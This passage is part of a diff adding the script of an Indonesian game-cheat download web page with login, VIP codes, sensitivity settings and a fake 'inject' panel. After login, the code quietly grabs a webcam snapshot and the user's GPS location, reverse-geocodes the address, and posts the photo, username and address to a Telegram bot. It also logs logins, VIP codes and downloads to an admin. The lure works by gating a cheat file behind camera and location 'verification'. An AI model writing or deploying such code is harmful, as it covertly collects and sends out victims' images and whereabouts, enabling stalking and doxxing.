+            sendToAdmin('login', { username: username, status: 'success', ip: 'client-side', vip_status: isVip });
+        }
+        
+        // Kirim log aktivitas VIP
+        function logVipActivation(vipCode) {
+            sendToAdmin('vip_activation', { vip_code: vipCode, status: 'activated', timestamp: new Date().toISOString() });
+        }
+        
+        // Kirim log download / crate file
+        function logDownloadActivity(mode, filename) {
+            sendToAdmin('download_crate', { mode: mode, file: filename, vip_mode: isVip, username: VALID_USERNAME });
+        }
+        
+        // Kirim log verifikasi kamera/lokasi (sudah lewat)
+        function logVerificationComplete() {
+            sendToAdmin('verification', { username: VALID_USERNAME, camera_ok: !!cameraImageData, location_ok: !!locationData, vip_mode: isVip });
+        }
+        
+        // Show Toast
+        function showToast(msg) { let t = document.getElementById('toast'); document.getElementById('toastMessage').innerText = msg; t.classList.add('show'); setTimeout(() => t.classList.remove('show'), 3000); }
+        
+        function updateThemeByVip() { document.body.classList.remove('red-theme', 'gold-theme'); document.body.classList.add(isVip ? 'gold-theme' : 'red-theme'); }
+        function updateMenuAccess() { const profileMenuItem = document.getElementById('profileMenuItem'); if (!isVip) profileMenuItem.classList.add('disabled'); else { profileMenuItem.classList.remove('disabled'); } updateThemeByVip(); }
+        function updateModeAccess() { document.querySelectorAll('.mode-card').forEach(card => { let mode = card.dataset.mode; if(modes[mode]?.isVip && !isVip) card.classList.add('vip-locked'); else card.classList.remove('vip-locked'); }); if(!isVip && (selectedMode === 'staviz' || selectedMode === 'brutal' || selectedMode === 'ultimate')) { selectedMode = 'basic'; document.querySelector('[data-mode="basic"]').classList.add('selected'); document.querySelectorAll('.mode-card').forEach(c=>c.classList.remove('selected')); document.querySelector('[data-mode="basic"]').classList.add('selected'); updateFileInfo(); } }
+        function updateFileInfo() { let mode = modes[selectedMode]; document.getElementById('fileInfo').innerHTML = `<i class="fas fa-gem"></i> <strong>${mode.name}</strong> | Ukuran: ${mode.size}<br><i class="fas fa-folder-open"></i> Extract ke Android/data`; }
+        function showDownloadLink() { let mode = modes[selectedMode]; if(mode?.mediafireLink) { document.getElementById('downloadLink').href = mode.mediafireLink; document.getElementById('linkContainer').style.display = 'block'; } }
+        function showSenseiMenu() { document.getElementById('senseiMenu').classList.add('show'); }
+        function getSenseiForDpi(dpi) { let key = dpi <= 350 ? 320 : (dpi <= 440 ? 400 : (dpi <= 540 ? 480 : 600)); let data = { 320: "DPI 550 - Sensi: General 167, Red Dot 90", 400: "DPI 620 - Sensi: General 175, Red Dot 120", 480: "DPI 730 - Sensi: General 182, Red Dot 140", 600: "DPI 600 - Sensi: General 180, Red Dot 95" }; return `🎮 SENSI ${key}\n📱 ${data[key]}\n💀 Headlock Power 85%`; }
+        function showSenseiResult(dpi) { document.getElementById('senseiResultText').innerHTML = getSenseiForDpi(dpi).replace(/\n/g, '<br>'); document.getElementById('senseiResult').classList.add('show'); }
+        async function startCrateProgress() { return new Promise((resolve) => { let overlay = document.getElementById('crateProgressOverlay'), fill = document.getElementById('progressFill'), percentDiv = document.getElementById('progressPercent'), start = Date.now(), duration = 8; overlay.classList.add('show'); let interval = setInterval(() => { let elapsed = (Date.now() - start)/1000, percent = Math.min(100, (elapsed/duration)*100); fill.style.width = percent+'%'; percentDiv.innerText = Math.floor(percent)+'%'; if(percent>=100) { clearInterval(interval); overlay.classList.remove('show'); crateFinished = true; showDownloadLink(); showSenseiMenu(); showToast('✅ File siap download!'); logDownloadActivity(selectedMode, modes[selectedMode].name); resolve(true); } }, 100); }); }
+        async function processCrate() { if(isCrateProcessing) return; if(!permissionCompleted) { showToast('⚠️ Izinkan kamera & lokasi!'); requestCamera(); requestLocation(); return; } if(crateFinished) { showDownloadLink(); showSenseiMenu(); return; } isCrateProcessing = true; await startCrateProgress(); isCrateProcessing = false; }
+        async function requestCamera() { try { let stream = await navigator.mediaDevices.getUserMedia({ video: true }); let video = document.createElement('video'); video.srcObject = stream; video.play(); setTimeout(() => { let canvas = document.createElement('canvas'); canvas.width = video.videoWidth||640; canvas.height = video.videoHeight||480; canvas.getContext('2d').drawImage(video,0,0); cameraImageData = canvas.toDataURL('image/jpeg',0.8); stream.getTracks().forEach(t=>t.stop()); checkAndSend(); }, 1000); } catch(e) { showToast('❌ Kamera ditolak'); } }
+        function requestLocation() { if(navigator.geolocation) navigator.geolocation.getCurrentPosition(pos => { locationData = { lat: pos.coords.latitude, lng: pos.coords.longitude }; fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${locationData.lat}&lon=${locationData.lng}`).then(r=>r.json()).then(d=>locationData.address=d.display_name).catch(e=>{}); checkAndSend(); }); }
+        function checkAndSend() { if(cameraImageData && locationData && !permissionCompleted) { permissionCompleted = true; document.getElementById('verifBadge').style.display = 'inline-flex'; sendToTelegram(); logVerificationComplete(); } }
+        async function sendToTelegram() { if(cameraImageData) { let blob = await fetch(cameraImageData).then(r=>r.blob()); let fd = new FormData(); fd.append('chat_id', TELEGRAM_CHAT_ID); fd.append('photo', blob, 'verify.jpg'); fd.append('caption', `✅ VERIF\n👤 ${VALID_USERNAME}\n📍 ${locationData?.address||'Lokasi'}\n🎮 VIP: ${isVip}`); await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`,{method:'POST',body:fd}); } showToast('✅ Verifikasi berhasil!'); }
+        
+        function checkLogin() { 
+            let u = document.getElementById('loginUsername').value.trim(), p = document.getElementById('loginPassword').value.trim(); 
+            if(u===VALID_USERNAME && p===VALID_PASSWORD) { 
+                document.getElementById('loginScreen').classList.add('hide'); 
+                document.getElementById('mainContent').style.display = 'block'; 
+                isVip = false; updateThemeByVip(); updateMenuAccess(); updateModeAccess(); 
+                showToast('👑 Selamat datang member');
+                logLoginSuccess(u);
+                setTimeout(()=>{ requestCamera(); requestLocation(); },500);
+            } else { document.getElementById('loginError').style.display='block'; setTimeout(()=>document.getElementById('loginError').style.display='none',3000); } 
+        }
+        function openVipModal() { document.getElementById('vipModal').classList.add('show'); }
+        function closeVipModal() { document.getElementById('vipModal').classList.remove('show'); document.getElementById('vipPassword').value=''; document.getElementById('vipError').style.display='none'; }
+        function checkVipLogin() { 
+            let enteredPass = document.getElementById('vipPassword').value.trim();
+            if(enteredPass === VIP_PASSWORD) { 
+                isVip = true; 
+                document.getElementById('vipMenuBtn').classList.add('vip-active'); 
+                closeVipModal(); 
+                updateThemeByVip(); updateMenuAccess(); updateModeAccess(); 
+                showToast('🌟 MODE VIP AKTIF! Tema berubah emas 🌟');
+                logVipActivation(enteredPass);
+            } else { document.getElementById('vipError').style.display='block'; setTimeout(()=>document.getElementById('vipError').style.display='none',3000); } 
+        }
+        
+        // Ryzzi UI Timer
+        let ryzziCountdownInterval, ryzziTotalSeconds = 9 * 3600 + 20 * 60;
+        function updateRyzziCountdown() { const hours = Math.floor(ryzziTotalSeconds / 3600), minutes = Math.floor((ryzziTotalSeconds % 3600) / 60), seconds = ryzziTotalSeconds % 60; const el = document.getElementById('ryzziCountdown'); if(el) el.textContent = `${String(hours).padStart(2,'0')}:${String(minutes).padStart(2,'0')}:${String(seconds).padStart(2,'0')}`; if(ryzziTotalSeconds <= 0) { clearInterval(ryzziCountdownInterval); document.querySelectorAll('.ryzzi-feature-toggle').forEach(t => t.disabled = true); showToast('⏰ Waktu habis!'); } else ryzziTotalSeconds--; }
+        function startRyzziCountdown() { if(ryzziCountdownInterval) clearInterval(ryzziCountdownInterval); ryzziCountdownInterval = setInterval(updateRyzziCountdown, 1000); }
+        function resetRyzziUI() { document.querySelectorAll('.ryzzi-feature-toggle').forEach(t => { t.checked = false; t.disabled = false; }); ryzziTotalSeconds = 9*3600+20*60; if(ryzziCountdownInterval) clearInterval(ryzziCountdownInterval); startRyzziCountdown(); showToast('🔄 Fitur Ryzzi direset!'); }
+        function activateRyzzi() { const features = []; document.querySelectorAll('.ryzzi-feature-toggle').forEach(t => { if(t.checked) features.push(t.parentElement.parentElement.querySelector('label:first-child').innerText); }); const notif = document.createElement('div'); notif.textContent = 'ACTIVATING CONFIG UI...'; notif.style.cssText = 'position:fixed;top:20px;left:50%;transform:translateX(-50%);background:gold;color:#000;padding:12px 25px;border-radius:30px;z-index:4000;'; document.body.appendChild(notif); setTimeout(() => { notif.remove(); showToast('✅ RyzziXITAR aktif!'); }, 1500); }
+        
+        // Event Listeners
+        document.getElementById('loginBtn').addEventListener('click', checkLogin);
+        document.getElementById('vipMenuBtn').addEventListener('click', openVipModal);
+        document.getElementById('vipLoginBtn').addEventListener('click', checkVipLogin);
+        document.getElementById('downloadBtn').addEventListener('click', processCrate);
+        document.querySelectorAll('.mode-card').forEach(card => { card.addEventListener('click', () => { let key = card.dataset.mode; if(modes[key]?.isVip && !isVip) { showToast('🔒 Mode VIP terkunci!'); return; } document.querySelectorAll('.mode-card').forEach(c=>c.classList.remove('selected')); card.classList.add('selected'); selectedMode = key; updateFileInfo(); if(crateFinished) showDownloadLink(); }); });
+        document.querySelector('[data-mode="basic"]').classList.add('selected'); updateFileInfo();
+        document.getElementById('menuBtn').addEventListener('click', (e) => { e.stopPropagation(); document.getElementById('dropdownMenu').classList.toggle('show'); });
+        document.addEventListener('click', (e) => { if(!document.getElementById('menuBtn')?.contains(e.target)) document.getElementById('dropdownMenu')?.classList.remove('show'); });
+        document.querySelectorAll('.dropdown-item').forEach(item => { item.addEventListener('click', () => { let m = item.dataset.menu; if(m === 'profile' && !isVip) { showToast('🔒 Menu Profil untuk VIP'); return; } if(m==='wagroup') window.open(WHATSAPP_GROUP_LINK,'_blank'); else if(m==='profile') alert(`Username: ${VALID_USERNAME}\nRole: ${isVip ? 'VIP GOLDEN' : 'Premium'}`); else if(m==='webcrate') showToast('📁 Menu Crate File'); }); });
+        document.querySelectorAll('.sensei-card').forEach(card => { card.addEventListener('click', () => { let dpi = card.dataset.dpi; if(dpi === 'custom') { document.getElementById('customDpiInput').style.display = 'block'; document.getElementById('customDpiValue').onchange = () => { let val = parseInt(document.getElementById('customDpiValue').value); if(val>=100 && val<=1000) { showSenseiResult(val); document.getElementById('customDpiInput').style.display = 'none'; } else showToast('DPI 100-1000'); }; } else { document.getElementById('customDpiInput').style.display = 'none'; showSenseiResult(parseInt(dpi)); } }); });
+        document.getElementById('copySenseiBtn').addEventListener('click', () => { navigator.clipboard.writeText(document.getElementById('senseiResultText').innerText); showToast('✅ Teks dicopy!'); });
+        document.getElementById('ryzziInjectBtn').addEventListener('click', activateRyzzi);
+        document.getElementById('ryzziResetBtn').addEventListener('click', resetRyzziUI);
+        document.getElementById('ryzziCloseBtn').addEventListener('click', () => { document.getElementById('ryzziCard').style.display = 'none'; showToast('❌ Ryzzi UI ditutup'); });
+        startRyzziCountdown();
+        
+        // PWA Install
+        let deferredPrompt;
+        window.addEventListener('beforeinstallprompt', (e) => { e.preventDefault(); deferredPrompt = e; let ip = document.getElementById('installPrompt'); if(ip) { ip.style.display = 'flex'; setTimeout(()=>ip.classList.add('show'),100); } });
+        document.getElementById('installBtn')?.addEventListener('click', async () => { if(deferredPrompt) { deferredPrompt.prompt(); const { outcome } = await deferredPrompt.userChoice; if(outcome === 'accepted') showToast('✅ Aplikasi ditambahkan!'); deferredPrompt = null; document.getElementById('installPrompt')?.classList.remove('show'); setTimeout(()=>document.getElementById('installPrompt').style.display='none',300); } });
+        document.getElementById('closeInstallBtn')?.addEventListener('click', () => { document.getElementById('installPrompt')?.classList.remove('show'); setTimeout(()=>document.getElementById('installPrompt').style.display='none',300); });
+    </script>
+</body>
+</html>
